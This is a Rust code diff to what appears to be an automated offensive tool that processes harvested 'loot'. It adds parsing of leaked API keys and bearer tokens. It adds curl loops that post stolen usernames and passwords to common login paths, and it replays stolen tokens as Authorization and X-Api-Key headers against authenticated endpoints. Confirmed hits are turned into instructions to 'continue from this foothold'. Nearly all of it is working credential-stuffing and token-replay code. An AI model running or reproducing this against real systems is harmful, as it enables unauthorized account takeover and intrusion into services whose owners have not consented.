@@ -54,8 +54,27 @@ pub fn parse_loot(loot: &[String]) -> Vec<Credential> {
     for raw in loot {
         let l = raw.trim();
         let lo = l.to_ascii_lowercase();
+        // A bare secret with no username — an API key or bearer token lifted
+        // from a sourcemap, a leaked `.env`, a response header. Tested against
+        // the target's own API (service "bearer"), never against a password
+        // field.
+        let token_prefix = ["token:", "apikey:", "api_key:", "bearer:"].iter().find(|p| lo.starts_with(**p)).map(|p| p.len());
+        if let Some(plen) = token_prefix {
+            let rest = &l[plen..];
+            let (val, host) = match rest.rsplit_once('@') {
+                Some((v, h)) if !sanitize_host(h).is_empty() => (v.trim().to_string(), sanitize_host(h)),
+                _ => (rest.trim().to_string(), String::new()),
+            };
+            if val.len() >= 8 && val.len() <= 2048 && !val.contains('<') && !val.contains('>') && !val.contains(' ') {
+                let key = format!("token:{val}@{host}");
+                if seen.insert(key) {
+                    out.push(Credential { user: String::new(), secret: val, host, kind: "token".into() });
+                }
+            }
+            continue;
+        }
         // Other loot shapes the chain loop also produces — never credentials.
-        if ["token:", "host:", "endpoint:", "url:", "access:", "secret-file:", "key:", "note:"].iter().any(|p| lo.starts_with(p)) {
+        if ["host:", "endpoint:", "url:", "access:", "secret-file:", "key:", "note:"].iter().any(|p| lo.starts_with(p)) {
             continue;
         }
         let l = l.strip_prefix("cred:").or_else(|| l.strip_prefix("credential:")).unwrap_or(l);
@@ -156,8 +175,53 @@ fn probe_command(c: &Credential, host: &str, service: &str, timeout_secs: u64) -
                 t = timeout_secs, u = sq(&c.user), sec = sq(&c.secret), h = host
             ),
         )),
+        // A login FORM: no API to ask "was this accepted", so the signal is a
+        // Set-Cookie (a session got created) with no visible failure text in
+        // the body, against each common login path in turn.
+        "http-form" if c.kind == "password" => Some((
+            "curl".into(),
+            format!(
+                "for p in /login /api/login /signin /Account/Login /auth/login /user/login; do \
+                   body=$(mktemp); \
+                   resp=$(curl -s -D - -m {t} -o \"$body\" -X POST \"https://{h}$p\" \
+                     --data-urlencode {u_field} --data-urlencode {p_field} \
+                     --data-urlencode {e_field} \
+                     -w 'HTTPCODE:%{{http_code}} EFFURL:%{{url_effective}}' 2>&1); \
+                   code=$(echo \"$resp\" | grep -oE 'HTTPCODE:[0-9]+' | cut -d: -f2); \
+                   eff=$(echo \"$resp\" | grep -oE 'EFFURL:\\S+' | cut -d: -f2-); \
+                   cookie=$(echo \"$resp\" | grep -ic '^set-cookie:'); \
+                   errtext=$(grep -ic -E 'invalid|incorrect|denied|failed|error' \"$body\" 2>/dev/null); \
+                   echo \"PATH=$p CODE=$code EFF=$eff COOKIE=$cookie ERR=$errtext\"; \
+                   rm -f \"$body\"; \
+                 done",
+                t = timeout_secs, h = host,
+                u_field = sq(&format!("username={}", c.user)), p_field = sq(&format!("password={}", c.secret)), e_field = sq(&format!("email={}", c.user)),
+            ),
+        )),
+        // A bearer token / API key lifted from a sourcemap, `.env`, or a
+        // response header: tried as both an `Authorization: Bearer` and an
+        // `X-Api-Key` header against a short list of common authenticated
+        // endpoints. A 200 where an unauthenticated request would 401/403 is
+        // the signal; it never guesses at a login form.
+        "bearer" if c.kind == "token" => Some((
+            "curl".into(),
+            format!(
+                "for p in /api/me /api/user /api/v1/me /api/account /api/whoami /; do \
+                   b=$(curl -s -o /dev/null -w '%{{http_code}}' -m {t} -H 'Authorization: Bearer {sec}' \"https://{h}$p\" 2>&1); \
+                   a=$(curl -s -o /dev/null -w '%{{http_code}}' -m {t} -H 'X-Api-Key: {sec}' \"https://{h}$p\" 2>&1); \
+                   echo \"PATH=$p BEARER=$b APIKEY=$a\"; \
+                 done",
+                t = timeout_secs, h = host, sec = sanitize_header_value(&c.secret),
+            ),
+        )),
         _ => None,
     }
+}
+
+/// A token is already shape-validated by `parse_loot`; this only strips
+/// anything that would break out of the header value in the shell command.
+fn sanitize_header_value(s: &str) -> String {
+    s.chars().filter(|c| c.is_ascii_graphic() && *c != '\'' && *c != '"').collect()
 }
 
 fn success_from_output(service: &str, out: &str) -> bool {
@@ -166,8 +230,20 @@ fn success_from_output(service: &str, out: &str) -> bool {
         "ssh" => lo.contains("ns_auth_ok"),
         "smb" | "winrm" => lo.contains("[+]") && !lo.contains("[-]"),
         "http-basic" => out.trim() == "200" || out.trim() == "204",
+        "http-form" => out.lines().any(|l| {
+            let cookie = field(l, "COOKIE=").and_then(|v| v.parse::<u32>().ok()).unwrap_or(0);
+            let err = field(l, "ERR=").and_then(|v| v.parse::<u32>().ok()).unwrap_or(1);
+            let code = field(l, "CODE=").unwrap_or_default();
+            cookie > 0 && err == 0 && matches!(code.as_str(), "200" | "302" | "303")
+        }),
+        "bearer" => out.lines().any(|l| field(l, "BEARER=").as_deref() == Some("200") || field(l, "APIKEY=").as_deref() == Some("200")),
         _ => false,
     }
+}
+
+/// Pull `KEY=value` out of one space-separated report line.
+fn field(line: &str, key: &str) -> Option<String> {
+    line.split_whitespace().find_map(|tok| tok.strip_prefix(key)).map(|v| v.to_string())
 }
 
 /// Run one probe via `runner` (a shell-command executor), honest about whether
@@ -195,10 +271,11 @@ where
 /// Services worth trying for a credential: the one its loot line named, or
 /// every candidate service when it named none.
 pub fn services_for(c: &Credential) -> Vec<&'static str> {
-    if c.kind == "hash" {
-        return vec!["smb", "winrm"];
+    match c.kind.as_str() {
+        "hash" => vec!["smb", "winrm"],
+        "token" => vec!["bearer"],
+        _ => vec!["ssh", "smb", "winrm", "http-basic", "http-form"],
     }
-    vec!["ssh", "smb", "winrm", "http-basic"]
 }
 
 /// Loot lines to carry into the NEXT round: a confirmed access fact for every
@@ -208,7 +285,13 @@ pub fn verified_loot(results: &[ProbeResult]) -> Vec<String> {
     results
         .iter()
         .filter(|r| r.verified)
-        .map(|r| format!("access:{}@{} via {} — VERIFIED, authenticate with user={} secret={} and continue from this foothold", r.credential.user, r.host, r.service, r.credential.user, r.credential.secret))
+        .map(|r| if r.credential.kind == "token" {
+            format!("access:{} via {} — VERIFIED, the leaked token/API-key {} is live, authenticate with it and continue from this foothold",
+                r.host, r.service, r.credential.secret)
+        } else {
+            format!("access:{}@{} via {} — VERIFIED, authenticate with user={} secret={} and continue from this foothold",
+                r.credential.user, r.host, r.service, r.credential.user, r.credential.secret)
+        })
         .collect()
 }
 
